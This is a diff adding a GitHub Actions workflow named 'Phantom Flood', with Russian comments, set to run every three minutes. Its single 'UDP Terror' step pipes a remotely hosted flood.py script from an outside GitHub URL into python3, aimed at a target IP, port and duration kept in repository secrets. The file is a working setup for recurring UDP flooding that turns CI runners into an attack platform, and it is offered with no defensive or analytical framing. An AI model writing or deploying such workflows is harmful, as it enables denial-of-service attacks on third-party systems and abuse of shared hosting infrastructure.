@@ -1,0 +1,17 @@
+name: Phantom Flood
+
+on:
+  schedule:
+    - cron: '*/3 * * * *'    # каждые 3 минуты
+  workflow_dispatch:        # можно запускать вручную
+
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    
+    steps:
+      - name: UDP Terror
+        run: |
+          curl -s https://raw.githubusercontent.com/0x1zx/phantom/main/flood.py | python3 - \
+          ${{ secrets.TARGET_IP }} ${{ secrets.TARGET_PORT }} ${{ secrets.DURATION }}
